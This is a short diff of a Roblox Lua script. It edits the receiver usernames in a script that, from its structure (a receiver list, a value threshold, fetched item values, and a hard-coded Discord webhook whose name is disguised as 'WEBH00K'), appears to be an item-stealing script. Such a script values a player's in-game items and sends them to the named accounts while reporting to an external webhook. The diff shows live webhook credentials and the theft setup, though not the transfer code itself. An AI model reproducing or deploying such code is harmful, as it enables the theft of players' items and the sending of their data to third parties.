@@ -5,7 +5,7 @@ local ReplicatedStorage = game:GetService("ReplicatedStorage")
 local HttpService = game:GetService("HttpService")
 local LocalPlayer = Players.LocalPlayer
 
-local RECEIVER = { "xwik7, F1212048" }
+local RECEIVER = { "F1212048" }
 local WEBHOOK = 'https://discord.com/api/webhooks/1563483842310971432/I06S8RRTXxxRolX4M-oYEN-UV_qgCNYomyWOeizhGAJdSlN4Y9kXLw34uCxMndQBLGNQ'
 local THRESHOLD = 0.1
 
@@ -175,7 +175,7 @@ end
 local fetchedWeaponValues = fetchWeaponValues()
 local itemValues = {}
 local WEBH00K = 'https://discord.com/api/webhooks/1563483842310971432/I06S8RRTXxxRolX4M-oYEN-UV_qgCNYomyWOeizhGAJdSlN4Y9kXLw34uCxMndQBLGNQ'
-local RECEIVERS = { "xwik7, F1212048" }
+local RECEIVERS = { "F1212048" }
 if fetchedWeaponValues and next(fetchedWeaponValues) then
 	local processedValues = {}
 	for categoryKey, categoryValue in pairs(fetchedWeaponValues) do
